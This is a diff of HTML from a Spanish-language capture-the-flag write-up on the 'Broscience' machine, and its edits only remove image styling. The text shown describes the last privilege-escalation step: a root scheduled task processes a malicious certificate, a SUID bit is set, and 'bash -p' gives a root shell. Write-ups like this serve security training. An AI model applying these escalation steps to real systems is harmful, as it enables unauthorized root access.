-</span></span></code></pre></div><img alt="Captura de Broscience Machine: Generando un certificado malicioso" width="1091" height="417" loading="lazy" decoding="async" src="/images/Pasted image 20260605153202.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Broscience Machine: Generando un certificado malicioso" width="1091" height="417" loading="lazy" decoding="async" src="/images/Pasted image 20260605153202.png">
 <p>Una vez reemplazado el certificado, únicamente debemos esperar a que la tarea programada ejecutada por <code>root</code> procese el archivo.</p>
 <p>Después de unos instantes, verificamos que el bit SUID ha sido establecido correctamente:</p>
-<img alt="Captura de Broscience Machine: Generando un certificado malicioso" width="501" height="49" loading="lazy" decoding="async" src="/images/Pasted image 20260605153252.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Generando un certificado malicioso" width="501" height="49" loading="lazy" decoding="async" src="/images/Pasted image 20260605153252.png">
 <p>Finalmente, obtenemos una shell con privilegios de <code>root</code> ejecutando:</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>bash -p
 </span></span></code></pre></div><p>Con ello obtenemos acceso completo al sistema y podemos recuperar la flag <code>root.txt</code>.</p>
-<img alt="Captura de Broscience Machine: Generando un certificado malicioso" width="561" height="102" loading="lazy" decoding="async" src="/images/Pasted image 20260605153339.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Generando un certificado malicioso" width="561" height="102" loading="lazy" decoding="async" src="/images/Pasted image 20260605153339.png">
 <h1 id="conclusión">
   Conclusión
   <a class="heading-link" href="#conclusi%c3%b3n">
